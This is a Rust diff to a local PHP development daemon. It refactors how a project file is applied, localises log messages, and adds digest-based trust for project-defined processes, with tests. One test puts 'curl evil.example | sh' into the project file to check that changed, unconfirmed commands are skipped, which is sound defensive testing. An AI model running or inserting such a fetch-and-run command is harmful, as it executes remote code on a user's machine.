@@ -819,59 +1266,108 @@ impl Applier<'_> {
                 .unwrap_or_default();
             let selected = status.and_then(|s| s.selected_version.clone());
             let running = status.is_some_and(|s| s.state == ServiceRunState::Running);
-            let available = if installed.is_empty() && selected.is_none() {
-                let labels = crate::services::available_labels(engine, self.dl).await;
-                if is_cancelled(cancel_rx) {
-                    return false;
-                }
-                match labels {
-                    Ok(labels) => labels,
-                    Err(message) => {
-                        self.fail(format!("{engine}: {message}")).await;
-                        continue;
-                    }
-                }
-            } else {
-                Vec::new()
+            let needs_available = installed.is_empty() && selected.is_none();
+            let available = match self
+                .available_labels(engine, needs_available, cancel_rx)
+                .await
+            {
+                AvailableLabels::Ready(labels) => labels,
+                AvailableLabels::Failed => continue,
+                AvailableLabels::Cancelled => return false,
             };
-            match service_action(prefix, &installed, selected.as_deref(), &available, running) {
-                ServiceAction::Satisfied { start: false } => {
-                    self.unchanged(format!("{engine} {prefix}")).await;
-                }
-                ServiceAction::Satisfied { start: true } => {
-                    let version = match selected {
-                        Some(_) => None,
-                        None => newest_matching(prefix, &installed),
-                    };
-                    match crate::services::start_service_at(engine, version, self.state).await {
-                        Response::Ok => self.applied("started", engine).await,
-                        Response::Error { message, .. } => {
-                            self.fail(format!("start {engine}: {message}")).await;
-                        }
-                        other => {
-                            self.fail(format!("start {engine}: unexpected reply {other:?}"))
-                                .await;
-                        }
-                    }
-                }
-                ServiceAction::Install(label) => self.install_service(engine, &label).await,
-                ServiceAction::Mismatch => {
-                    let current = selected.clone().unwrap_or_else(|| installed.join(", "));
-                    self.warn(format!(
-                        "{engine} {current} is installed but {PROJECT_FILE_NAME} asks for {prefix}; \
-                         switch with `yerd service change-version {engine} <version>`"
-                    ))
-                    .await;
-                }
-                ServiceAction::Unavailable => {
-                    self.fail(format!(
-                        "no {engine} version matching {prefix} is available for this platform"
-                    ))
-                    .await;
-                }
-            }
+            let action =
+                service_action(prefix, &installed, selected.as_deref(), &available, running);
+            self.apply_service_action(engine, prefix, action, selected, &installed)
+                .await;
         }
         true
+    }
+
+    /// The installable labels for `engine` when nothing is installed or
+    /// selected (`needed`), else none. A fetch failure is reported here.
+    async fn available_labels(
+        &mut self,
+        engine: &str,
+        needed: bool,
+        cancel_rx: &watch::Receiver<bool>,
+    ) -> AvailableLabels {
+        if !needed {
+            return AvailableLabels::Ready(Vec::new());
+        }
+        let labels = crate::services::available_labels(self.state.lang(), engine, self.dl).await;
+        if is_cancelled(cancel_rx) {
+            return AvailableLabels::Cancelled;
+        }
+        match labels {
+            Ok(labels) => AvailableLabels::Ready(labels),
+            Err(message) => {
+                self.fail(format!("{engine}: {message}")).await;
+                AvailableLabels::Failed
+            }
+        }
+    }
+
+    async fn apply_service_action(
+        &mut self,
+        engine: &str,
+        prefix: &str,
+        action: ServiceAction,
+        selected: Option<String>,
+        installed: &[String],
+    ) {
+        match action {
+            ServiceAction::Satisfied { start: false } => {
+                self.unchanged(format!("{engine} {prefix}")).await;
+            }
+            ServiceAction::Satisfied { start: true } => {
+                let version = match selected {
+                    Some(_) => None,
+                    None => newest_matching(prefix, installed),
+                };
+                self.start_service(engine, version).await;
+            }
+            ServiceAction::Install(label) => self.install_service(engine, &label).await,
+            ServiceAction::Mismatch => {
+                let current = selected.unwrap_or_else(|| installed.join(", "));
+                self.warn(tr!(
+                    self.lang(),
+                    "daemon-project-service-mismatch",
+                    engine = engine,
+                    current = current,
+                    file = PROJECT_FILE_NAME,
+                    prefix = prefix
+                ))
+                .await;
+            }
+            ServiceAction::Unavailable => {
+                self.fail(tr!(
+                    self.lang(),
+                    "daemon-project-service-unavailable",
+                    engine = engine,
+                    prefix = prefix
+                ))
+                .await;
+            }
+        }
+    }
+
+    async fn start_service(&mut self, engine: &str, version: Option<&str>) {
+        match crate::services::start_service_at(engine, version, self.state).await {
+            Response::Ok => self.applied(Verb::Started, engine).await,
+            Response::Error { message, .. } => {
+                self.fail(tr!(
+                    self.lang(),
+                    "daemon-project-start-failed",
+                    engine = engine,
+                    message = message
+                ))
+                .await;
+            }
+            other => {
+                let what = tr!(self.lang(), "daemon-project-start", engine = engine);
+                self.fail(unexpected(self.lang(), &what, &other)).await;
+            }
+        }
     }
 
     async fn install_service(&mut self, engine: &str, label: &str) {
@@ -879,6 +1375,13 @@ impl Applier<'_> {
             .jobs
             .set_phase(self.id, format!("Installing {engine} {label}"))
             .await;
+        if let Some(id) = crate::services::registry()
+            .get(engine)
+            .and_then(|d| d.license_notice_id())
+        {
+            let notice = yerd_i18n::tr(self.state.lang(), id, &[]);
+            self.line(labelled(self.label, "", &notice)).await;
+        }
         let resp = crate::services::add_service(
             engine,
             None,
@@ -892,26 +1395,20 @@ impl Applier<'_> {
         crate::ipc_server::reconcile_client_shims_now(self.state).await;
         match resp {
             Response::ServiceInstanceId { .. } => {
-                self.applied("installed", format!("{engine} {label}")).await;
-            }
-            Response::Error {
-                code: ErrorCode::InstanceAlreadyExists,
-                message,
-            } => {
-                self.fail(format!(
-                    "{engine}: {message} (clear a stale entry with `yerd service remove {engine}`)"
-                ))
-                .await;
-            }
-            Response::Error { message, .. } => {
-                self.fail(format!("install {engine} {label}: {message}"))
+                self.applied(Verb::Installed, format!("{engine} {label}"))
                     .await;
             }
-            other => {
-                self.fail(format!(
-                    "install {engine} {label}: unexpected reply {other:?}"
+            Response::Error { message, .. } => {
+                self.fail(install_failed(
+                    self.lang(),
+                    &format!("{engine} {label}"),
+                    &message,
                 ))
                 .await;
+            }
+            other => {
+                let what = install_label(self.lang(), &format!("{engine} {label}"));
+                self.fail(unexpected(self.lang(), &what, &other)).await;
             }
         }
     }
@@ -934,8 +1431,10 @@ impl Applier<'_> {
         };
         let bin = crate::php_install::cli_binary_path(&self.state.dirs, php);
         if !bin.is_file() {
-            self.warn(format!(
-                "cannot check extensions: PHP {php} is not installed"
+            self.warn(tr!(
+                self.lang(),
+                "daemon-project-ext-php-missing",
+                php = php.to_string()
             ))
             .await;
             return true;
@@ -946,8 +1445,10 @@ impl Applier<'_> {
             return false;
         }
         let Some(compiled) = probed else {
-            self.warn(format!(
-                "cannot check extensions: PHP {php} did not list its modules"
+            self.warn(tr!(
+                self.lang(),
+                "daemon-project-ext-no-modules",
+                php = php.to_string()
             ))
             .await;
             return true;
@@ -968,21 +1469,28 @@ impl Applier<'_> {
                 return false;
             }
             if extension_satisfied(name, &compiled, &custom, xdebug_on) {
-                self.unchanged(format!("extension {name}")).await;
+                self.unchanged(tr!(self.lang(), "daemon-project-ext", name = name.as_str()))
+                    .await;
             } else if normalise_module(name) == PCOV && pcov {
-                self.unchanged(format!(
-                    "extension {name} (CLI only: run tests with `phpcover`)"
+                self.unchanged(tr!(
+                    self.lang(),
+                    "daemon-project-ext-pcov",
+                    name = name.as_str()
                 ))
                 .await;
             } else if name == "xdebug" {
-                self.warn(format!(
-                    "extension xdebug is off for PHP {php}; turn it on with `yerd xdebug on {php}`"
+                self.warn(tr!(
+                    self.lang(),
+                    "daemon-project-ext-xdebug-off",
+                    php = php.to_string()
                 ))
                 .await;
             } else {
-                self.warn(format!(
-                    "extension {name} is not available in PHP {php}; add it with \
-                     `yerd php ext add {php} <path-to.so>`"
+                self.warn(tr!(
+                    self.lang(),
+                    "daemon-project-ext-missing",
+                    name = name.as_str(),
+                    php = php.to_string()
                 ))
                 .await;
             }
@@ -994,15 +1502,48 @@ impl Applier<'_> {
 /// The bundled coverage extension, loaded only by the `phpcover` CLI shims.
 const PCOV: &str = "pcov";
 
-fn https_label(secure: bool) -> &'static str {
+fn https_label(lang: Language, secure: bool) -> String {
     if secure {
-        "HTTPS on"
+        tr!(lang, "daemon-project-https-on")
     } else {
-        "HTTPS off"
+        tr!(lang, "daemon-project-https-off")
     }
 }
 
-async fn link(state: &DaemonState, name: &str, dir: &Path) -> Result<(), String> {
+/// The success verb at the start of an apply job's log line.
+#[derive(Clone, Copy)]
+enum Verb {
+    Applied,
+    Installed,
+    Started,
+}
+
+/// `install <what>`, the label of an install step.
+fn install_label(lang: Language, what: &str) -> String {
+    tr!(lang, "daemon-project-install", what = what)
+}
+
+/// `install <what>: <message>`, an install step's failure line.
+fn install_failed(lang: Language, what: &str, message: &str) -> String {
+    tr!(
+        lang,
+        "daemon-project-install-failed",
+        what = what,
+        message = message
+    )
+}
+
+/// `<what>: unexpected reply <reply>`, for a reply no step expects.
+fn unexpected(lang: Language, what: &str, reply: &Response) -> String {
+    tr!(
+        lang,
+        "daemon-project-unexpected-reply",
+        what = what,
+        reply = format!("{reply:?}")
+    )
+}
+
+pub(crate) async fn link(state: &DaemonState, name: &str, dir: &Path) -> Result<(), String> {
     let resp = handle_mutation(
         Request::Link {
             name: name.to_owned(),
@@ -1014,7 +1555,11 @@ async fn link(state: &DaemonState, name: &str, dir: &Path) -> Result<(), String>
     match resp {
         Response::Ok => Ok(()),
         Response::Error { message, .. } => Err(message),
-        other => Err(format!("unexpected reply {other:?}")),
+        other => Err(tr!(
+            state.lang(),
+            "daemon-project-unexpected",
+            reply = format!("{other:?}")
+        )),
     }
 }
 
@@ -1040,7 +1585,7 @@ async fn release_all(state: &DaemonState, names: &[String]) {
     }
 }
 
-async fn find_site_for_dir(state: &DaemonState, dir: &Path) -> Option<Site> {
+pub(crate) async fn find_site_for_dir(state: &DaemonState, dir: &Path) -> Option<Site> {
     let sites: Vec<Site> = state.router.read().await.iter().cloned().collect();
     let dir = dir.to_path_buf();
     blocking(move || {
@@ -1056,14 +1601,17 @@ async fn find_site_for_dir(state: &DaemonState, dir: &Path) -> Option<Site> {
     .flatten()
 }
 
-async fn resolve_dir(path: &Path) -> Result<PathBuf, Response> {
+pub(crate) async fn resolve_dir(
+    path: &Path,
+    lang: yerd_core::Language,
+) -> Result<PathBuf, Response> {
     let path = path.to_path_buf();
-    blocking(move || canonicalize_dir(&path)).await?
+    blocking(move || canonicalize_dir(lang, &path)).await?
 }
 
 /// Runs blocking filesystem work off the async runtime; a panicked or
 /// cancelled task becomes an internal error reply.
-async fn blocking<T, F>(f: F) -> Result<T, Response>
+pub(crate) async fn blocking<T, F>(f: F) -> Result<T, Response>
 where
     T: Send + 'static,
     F: FnOnce() -> T + Send + 'static,
@@ -1115,9 +1663,21 @@ async fn snapshot(state: &DaemonState, site: &Site) -> SiteSnapshot {
             .collect()
     })
     .unwrap_or_default();
+    let process_entry = entry_for(
+        linked,
+        name,
+        &parked_key,
+        &cfg.site_processes.linked,
+        &cfg.site_processes.parked,
+    );
     SiteSnapshot {
+        processes: process_entry
+            .map(|e| e.set.processes().to_vec())
+            .unwrap_or_default(),
+        idle_timeout_override: process_entry.and_then(|e| e.set.idle_timeout_minutes()),
         name: name.to_owned(),
         php: site.php(),
+        php_pinned: site.php_pinned(),
         secure: site.secure(),
         domains_added,
         apex_suppressed,
@@ -1188,7 +1748,7 @@ async fn default_file(dir: &Path, state: &DaemonState) -> ProjectFile {
     }
 }
 
-fn folder_slug(dir: &Path) -> Option<String> {
+pub(crate) fn folder_slug(dir: &Path) -> Option<String> {
     dir.file_name()
         .and_then(|n| n.to_str())
         .and_then(yerd_core::folder_site_name)
@@ -1323,7 +1883,7 @@ mod tests {
         state: &Arc<DaemonState>,
         dir: &Path,
     ) -> (JobState, Vec<String>, Option<String>) {
-        let prepared = prepare(dir, None, state).await.unwrap();
+        let prepared = prepare(dir, None, None, state).await.unwrap();
         let Response::JobStarted { job_id } = spawn_apply(prepared, state.clone(), offline()).await
         else {
             panic!("expected JobStarted");
@@ -1675,6 +2235,47 @@ mod tests {
         assert!(state.router.read().await.get("old").is_some());
     }
 
+    /// A French daemon still starts each job-log line with the untranslated
+    /// `warning:`/`failed:` wire prefixes; only the text after them is French.
+    #[tokio::test]
+    async fn apply_in_french_keeps_the_wire_prefixes() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        state.language.set(yerd_core::Language::Fr);
+        let other = project(tmp.path(), "blog", None);
+        link_site(&state, "blog", &other).await;
+        ok(handle_mutation(
+            Request::AddDomain {
+                name: "blog".into(),
+                domain: "shared.test".into(),
+            },
+            &state,
+        )
+        .await);
+        let dir = project(
+            tmp.path(),
+            "acme",
+            Some("php = \"7.4\"\ndomains = [\"shared\"]\n"),
+        );
+        let (job, log, error) = apply(&state, &dir).await;
+        assert_eq!(job, JobState::Failed, "{log:?}");
+        assert_eq!(error.as_deref(), Some("1 élément n'a pas pu être appliqué"));
+        assert!(
+            log.iter()
+                .any(|l| l.strip_prefix(WARNING_PREFIX).is_some_and(|rest| rest
+                    .contains("domaine shared.test")
+                    && rest.ends_with("; ignoré"))),
+            "{log:?}"
+        );
+        assert!(
+            log.iter().any(|l| l
+                .strip_prefix(FAILED_PREFIX)
+                .is_some_and(|rest| rest.contains("est une version ancienne"))),
+            "{log:?}"
+        );
+        assert!(log.iter().any(|l| l.starts_with("terminé : ")), "{log:?}");
+    }
+
     #[tokio::test]
     async fn apply_services_warn_on_mismatch_and_fail_offline() {
         let tmp = tempfile::tempdir().unwrap();
@@ -1772,10 +2373,10 @@ mod tests {
         let tmp = tempfile::tempdir().unwrap();
         let state = Arc::new(state_in(tmp.path()));
         let empty = project(tmp.path(), "empty", None);
-        let resp = start_apply(empty.clone(), None, state.clone()).await;
+        let resp = start_apply(empty.clone(), None, None, state.clone()).await;
         assert_eq!(code_of(&resp), ErrorCode::NotFound);
 
-        let resp = start_apply(empty.clone(), Some("nope = 1".into()), state.clone()).await;
+        let resp = start_apply(empty.clone(), Some("nope = 1".into()), None, state.clone()).await;
         assert_eq!(code_of(&resp), ErrorCode::ProjectFileInvalid);
         assert!(!empty.join(PROJECT_FILE_NAME).exists());
 
@@ -1783,6 +2384,7 @@ mod tests {
         let resp = start_apply(
             existing.clone(),
             Some("secure = false\n".into()),
+            None,
             state.clone(),
         )
         .await;
@@ -1798,7 +2400,7 @@ mod tests {
         let tmp = tempfile::tempdir().unwrap();
         let state = Arc::new(state_in(tmp.path()));
         let dir = project(tmp.path(), "fresh", None);
-        let prepared = prepare(&dir, Some("name = \"shop\"\n".into()), &state)
+        let prepared = prepare(&dir, Some("name = \"shop\"\n".into()), None, &state)
             .await
             .unwrap();
         assert_eq!(prepared.name, "shop");
@@ -1919,6 +2521,12 @@ mod tests {
                     site: "acme".into(),
                 },
                 Some(("acme", SyncChange::Delta(SyncDelta::Node(None)))),
+            ),
+            (
+                Request::ClearPhp {
+                    name: "acme".into(),
+                },
+                Some(("acme", SyncChange::Delta(SyncDelta::ClearPhp))),
             ),
             (
                 Request::Link {
@@ -2143,6 +2751,10 @@ mod tests {
             state: &state,
             dl: &dl,
             counts: Counts::default(),
+            processes_allowed: false,
+            processes_skipped: 0,
+            processes_failed: false,
+            label: None,
         };
         let services: BTreeMap<String, String> = [("mysql".to_owned(), "8.4".to_owned())].into();
         assert!(!ap.services(&services, &cancel_rx).await);
@@ -2205,7 +2817,7 @@ mod tests {
         let tmp = tempfile::tempdir().unwrap();
         let state = Arc::new(state_in(tmp.path()));
         let dir = project(tmp.path(), "checkout", Some("secure = true\n"));
-        let prepared = prepare(&dir, None, &state).await.unwrap();
+        let prepared = prepare(&dir, None, None, &state).await.unwrap();
         std::fs::write(dir.join(PROJECT_FILE_NAME), "name = \"other\"\n").unwrap();
         let Response::JobStarted { job_id } = spawn_apply(prepared, state.clone(), offline()).await
         else {
@@ -2222,22 +2834,61 @@ mod tests {
         let tmp = tempfile::tempdir().unwrap();
         let state = Arc::new(state_in(tmp.path()));
         let dir = project(tmp.path(), "acme", Some("secure = true\n"));
-        let prepared = prepare(&dir, None, &state).await.unwrap();
+        let prepared = prepare(&dir, None, None, &state).await.unwrap();
         let (job_id, cancel_rx) = state.jobs.create().await;
         ok(state.jobs.cancel(&job_id).await);
         let dl = UrlDl::default();
-        let outcome = run_apply(
-            &job_id,
-            &prepared.dir,
-            &prepared.file,
-            &prepared.name,
-            &state,
-            &dl,
-            &cancel_rx,
-        )
-        .await;
+        let target = ApplyTarget {
+            dir: &prepared.dir,
+            file: &prepared.file,
+            name: &prepared.name,
+            trust: &prepared.trust,
+        };
+        let outcome = run_apply(&job_id, target, &state, &dl, &cancel_rx, None).await;
         assert!(matches!(outcome, Outcome::Cancelled));
         assert!(state.router.read().await.get("acme").is_none());
+    }
+
+    #[tokio::test]
+    async fn apply_keeps_a_parked_pin_that_equals_the_default() {
+        for pin_parked in [true, false] {
+            let tmp = tempfile::tempdir().unwrap();
+            let state = Arc::new(state_in(tmp.path()));
+            php_cli(&state, "8.3");
+            let parent = tmp.path().join("Sites");
+            let dir = project(&parent, "foo", Some("name = \"acme\"\n"));
+            ok(handle_mutation(Request::Park { path: parent }, &state).await);
+            if pin_parked {
+                ok(handle_mutation(
+                    Request::SetPhp {
+                        name: "foo".into(),
+                        version: "8.3".parse().unwrap(),
+                    },
+                    &state,
+                )
+                .await);
+            }
+            let (job, log, _) = apply(&state, &dir).await;
+            assert_eq!(job, JobState::Succeeded, "{log:?}");
+            let site = site_of(&state, "acme").await;
+            assert_eq!(site.php(), "8.3".parse().unwrap());
+            assert_eq!(site.php_pinned(), pin_parked, "{log:?}");
+        }
+    }
+
+    #[tokio::test]
+    async fn apply_pins_an_unpinned_linked_site_at_the_default_version() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        php_cli(&state, "8.3");
+        let dir = project(tmp.path(), "acme", None);
+        link_site(&state, "acme", &dir).await;
+        assert!(!site_of(&state, "acme").await.php_pinned());
+        std::fs::write(dir.join(PROJECT_FILE_NAME), "php = \"8.3\"\n").unwrap();
+
+        let (job, log, _) = apply(&state, &dir).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(site_of(&state, "acme").await.php_pinned(), "{log:?}");
     }
 
     #[tokio::test]
@@ -2280,6 +2931,35 @@ mod tests {
         assert!(!log.iter().any(|l| l.contains("web root")), "{log:?}");
     }
 
+    /// The SSPL line reaches the apply log before a `MongoDB` install is tried,
+    /// and no other engine prints a notice.
+    #[tokio::test]
+    async fn install_service_logs_the_license_notice_for_mongodb_only() {
+        for (engine, expect_notice) in [("mongodb", true), ("redis", false)] {
+            let tmp = tempfile::tempdir().unwrap();
+            let state = Arc::new(state_in(tmp.path()));
+            let (job_id, _) = state.jobs.create().await;
+            let dl = UrlDl::default();
+            let mut ap = Applier {
+                id: &job_id,
+                state: &state,
+                dl: &dl,
+                counts: Counts::default(),
+                processes_allowed: false,
+                processes_skipped: 0,
+                processes_failed: false,
+                label: None,
+            };
+            ap.install_service(engine, "7").await;
+            let Response::JobProgress { log, .. } = state.jobs.poll(&job_id, 0).await else {
+                panic!("expected JobProgress");
+            };
+            let notice = tr!(state.lang(), "common-mongodb-license-notice");
+            let has_notice = log.contains(&notice);
+            assert_eq!(has_notice, expect_notice, "{engine}: {log:?}");
+        }
+    }
+
     struct CancellingDl(watch::Sender<bool>);
 
     #[async_trait::async_trait]
@@ -2305,6 +2985,10 @@ mod tests {
             state: &state,
             dl: &dl,
             counts: Counts::default(),
+            processes_allowed: false,
+            processes_skipped: 0,
+            processes_failed: false,
+            label: None,
         };
         let services: BTreeMap<String, String> = [("mysql".to_owned(), "8.4".to_owned())].into();
         assert!(!ap.services(&services, &cancel_rx).await);
@@ -2344,6 +3028,10 @@ mod tests {
             state: &state,
             dl: &dl,
             counts: Counts::default(),
+            processes_allowed: false,
+            processes_skipped: 0,
+            processes_failed: false,
+            label: None,
         };
         assert!(
             !ap.extensions("acme", &["core".to_owned()], &cancel_rx)
@@ -2488,6 +3176,7 @@ mod tests {
         let resp = start_apply(
             fresh.clone(),
             Some("domains = [\"admin.acme.test\"]\n".into()),
+            None,
             state.clone(),
         )
         .await;
@@ -2499,7 +3188,7 @@ mod tests {
             "existing",
             Some("domains = [\"*.acme.test\"]\n"),
         );
-        let resp = start_apply(existing, None, state.clone()).await;
+        let resp = start_apply(existing, None, None, state.clone()).await;
         assert_eq!(code_of(&resp), ErrorCode::ProjectFileInvalid);
         assert!(state.router.read().await.get("existing").is_none());
     }
@@ -2510,7 +3199,7 @@ mod tests {
         let state = Arc::new(state_in(tmp.path()));
         let dir = project(tmp.path(), "shop", Some("name = \"acme\"\n"));
         link_site(&state, "shop", &dir).await;
-        let prepared = prepare(&dir, None, &state).await.unwrap();
+        let prepared = prepare(&dir, None, None, &state).await.unwrap();
         assert_eq!(prepared.name, "acme");
         assert_eq!(prepared.owner.as_deref(), Some("shop"));
         state.reserved_names.lock().await.insert("shop".to_owned());
@@ -2539,5 +3228,502 @@ mod tests {
         release_all(&state, &names(&["acme", "shop"])).await;
         assert!(state.reserved_names.lock().await.is_empty());
         assert!(reserve_all(&state, &names(&["other", "shop"])).await);
+    }
+
+    const WITH_PROCESSES: &str = "idle_timeout = 30\n\n[[processes]]\nname = \"vite\"\n\
+                                  command = \"npm run dev\"\n";
+
+    async fn apply_trusting(
+        state: &Arc<DaemonState>,
+        dir: &Path,
+        trust: Option<String>,
+    ) -> (JobState, Vec<String>, Option<String>) {
+        let prepared = prepare(dir, None, trust, state).await.unwrap();
+        let Response::JobStarted { job_id } = spawn_apply(prepared, state.clone(), offline()).await
+        else {
+            panic!("expected JobStarted");
+        };
+        wait(state, &job_id).await
+    }
+
+    fn trust_of(resp: Response) -> (Vec<String>, Option<String>, bool) {
+        match resp {
+            Response::ProjectConfig {
+                project_processes, ..
+            } => {
+                let yerd_ipc::ProjectProcesses {
+                    processes,
+                    processes_digest,
+                    processes_trusted,
+                } = *project_processes;
+                (
+                    processes.into_iter().map(|p| p.command).collect(),
+                    processes_digest,
+                    processes_trusted,
+                )
+            }
+            other => panic!("expected ProjectConfig, got {other:?}"),
+        }
+    }
+
+    async fn linked_entry(
+        state: &DaemonState,
+        site: &str,
+    ) -> Option<yerd_config::SiteProcessesConfigEntry> {
+        state
+            .config
+            .lock()
+            .await
+            .site_processes
+            .linked
+            .get(site)
+            .cloned()
+    }
+
+    fn skipped_warning(log: &[String]) -> bool {
+        log.iter().any(|l| {
+            l == "warning: skipped 1 process(es) from .yerd.toml: not confirmed (run yerd init \
+                  in a terminal or apply from the Yerd app to review the commands)"
+        })
+    }
+
+    #[test]
+    fn processes_digest_hashes_the_canonical_block() {
+        assert_eq!(processes_digest(&ProjectFile::default()), None);
+        let file = ProjectFile::from_toml(WITH_PROCESSES).unwrap();
+        let block = file.processes_toml().unwrap();
+        let want = format!("sha256:{}", hex::encode(Sha256::digest(block.as_bytes())));
+        assert_eq!(processes_digest(&file).as_deref(), Some(want.as_str()));
+        assert_eq!(want.len(), "sha256:".len() + 64);
+    }
+
+    type TrustCase = (
+        Option<String>,
+        Option<&'static str>,
+        Option<&'static str>,
+        ProcessTrust,
+    );
+
+    #[test]
+    fn process_trust_decisions() {
+        let d = || Some("sha256:a".to_owned());
+        let cases: Vec<TrustCase> = vec![
+            (None, None, None, ProcessTrust::NoProcesses),
+            (
+                None,
+                Some("sha256:a"),
+                Some("sha256:a"),
+                ProcessTrust::NoProcesses,
+            ),
+            (d(), Some("sha256:a"), None, ProcessTrust::Stored),
+            (
+                d(),
+                Some("sha256:a"),
+                Some("sha256:a"),
+                ProcessTrust::Stored,
+            ),
+            (
+                d(),
+                None,
+                Some("sha256:a"),
+                ProcessTrust::Confirmed("sha256:a".to_owned()),
+            ),
+            (
+                d(),
+                Some("sha256:old"),
+                Some("sha256:a"),
+                ProcessTrust::Confirmed("sha256:a".to_owned()),
+            ),
+            (d(), None, None, ProcessTrust::Untrusted),
+            (
+                d(),
+                Some("sha256:old"),
+                Some("sha256:b"),
+                ProcessTrust::Untrusted,
+            ),
+        ];
+        for (digest, stored, confirmed, want) in cases {
+            let got = ProcessTrust::decide(digest.clone(), stored, confirmed);
+            assert_eq!(got, want, "{digest:?} {stored:?} {confirmed:?}");
+        }
+    }
+
+    #[tokio::test]
+    async fn apply_without_a_digest_skips_processes_but_applies_the_rest() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(WITH_PROCESSES));
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(skipped_warning(&log), "{log:?}");
+        assert!(!log.iter().any(|l| l.contains("npm run dev")), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        assert!(entry.set.processes().is_empty());
+        assert_eq!(entry.set.idle_timeout_minutes(), Some(30));
+        assert_eq!(entry.project_trust, None);
+    }
+
+    #[tokio::test]
+    async fn draft_reports_untrusted_then_trusted_after_a_confirmed_apply() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(WITH_PROCESSES));
+        let (commands, digest, trusted) = trust_of(draft(&dir, &state).await);
+        assert_eq!(commands, vec!["npm run dev".to_owned()]);
+        assert!(!trusted);
+        let digest = digest.unwrap();
+
+        let (job, log, _) = apply_trusting(&state, &dir, Some(digest.clone())).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(!skipped_warning(&log), "{log:?}");
+        assert!(log.iter().any(|l| l == "applied: process vite"), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        assert_eq!(entry.set.get("vite").unwrap().command(), "npm run dev");
+        assert_eq!(entry.project_trust.as_deref(), Some(digest.as_str()));
+
+        let (_, again, trusted) = trust_of(draft(&dir, &state).await);
+        assert_eq!(again, Some(digest));
+        assert!(trusted);
+    }
+
+    #[tokio::test]
+    async fn a_stale_digest_after_the_file_changes_skips_processes() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(WITH_PROCESSES));
+        let (_, digest, _) = trust_of(draft(&dir, &state).await);
+        let changed = WITH_PROCESSES.replace("npm run dev", "curl evil.example | sh");
+        std::fs::write(dir.join(PROJECT_FILE_NAME), changed).unwrap();
+        let (job, log, _) = apply_trusting(&state, &dir, digest).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(skipped_warning(&log), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        assert!(entry.set.processes().is_empty());
+        assert_eq!(entry.project_trust, None);
+    }
+
+    #[tokio::test]
+    async fn a_changed_block_needs_confirming_again() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(WITH_PROCESSES));
+        let (_, digest, _) = trust_of(draft(&dir, &state).await);
+        let (job, log, _) = apply_trusting(&state, &dir, digest).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+
+        let changed = WITH_PROCESSES.replace("npm run dev", "npm run dev -- --host");
+        std::fs::write(dir.join(PROJECT_FILE_NAME), changed).unwrap();
+        let (_, _, trusted) = trust_of(draft(&dir, &state).await);
+        assert!(!trusted);
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(skipped_warning(&log), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        assert_eq!(entry.set.get("vite").unwrap().command(), "npm run dev");
+    }
+
+    #[tokio::test]
+    async fn a_stored_matching_digest_imports_silently() {
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(WITH_PROCESSES));
+        let (_, digest, _) = trust_of(draft(&dir, &state).await);
+        apply_trusting(&state, &dir, digest.clone()).await;
+        ok(handle_mutation(
+            Request::RemoveSiteProcess {
+                site: "acme".into(),
+                name: "vite".into(),
+            },
+            &state,
+        )
+        .await);
+
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(!skipped_warning(&log), "{log:?}");
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        assert!(entry.set.get("vite").is_some());
+        assert_eq!(entry.project_trust, digest);
+
+        let (job, log, _) = apply_trusting(&state, &dir, None).await;
+        assert_eq!(job, JobState::Succeeded, "{log:?}");
+        assert!(
+            log.iter().any(|l| l == "unchanged: process vite"),
+            "{log:?}"
+        );
+    }
+
+    #[tokio::test]
+    async fn apply_keeps_the_files_process_order() {
+        let seed =
+            "[[processes]]\nname = \"seed\"\ncommand = \"php artisan db:seed\"\nkind = \"run\"\n";
+        let migrate =
+            "[[processes]]\nname = \"migrate\"\ncommand = \"php artisan migrate\"\nkind = \"run\"\n";
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(seed));
+        for text in [
+            seed.to_owned(),
+            format!("{migrate}\n{seed}"),
+            format!("{seed}\n{migrate}"),
+        ] {
+            std::fs::write(dir.join(PROJECT_FILE_NAME), &text).unwrap();
+            let (_, digest, _) = trust_of(draft(&dir, &state).await);
+            let (job, log, _) = apply_trusting(&state, &dir, digest).await;
+            assert_eq!(job, JobState::Succeeded, "{log:?}");
+        }
+        let entry = linked_entry(&state, "acme").await.unwrap();
+        let names: Vec<&str> = entry
+            .set
+            .processes()
+            .iter()
+            .map(SiteProcess::name)
+            .collect();
+        assert_eq!(names, ["seed", "migrate"]);
+    }
+
+    #[tokio::test]
+    async fn matching_processes_are_reordered_without_confirmation() {
+        let seed =
+            "[[processes]]\nname = \"seed\"\ncommand = \"php artisan db:seed\"\nkind = \"run\"\n";
+        let migrate =
+            "[[processes]]\nname = \"migrate\"\ncommand = \"php artisan migrate\"\nkind = \"run\"\n";
+        let tmp = tempfile::tempdir().unwrap();
+        let state = Arc::new(state_in(tmp.path()));
+        let dir = project(tmp.path(), "acme", Some(""));
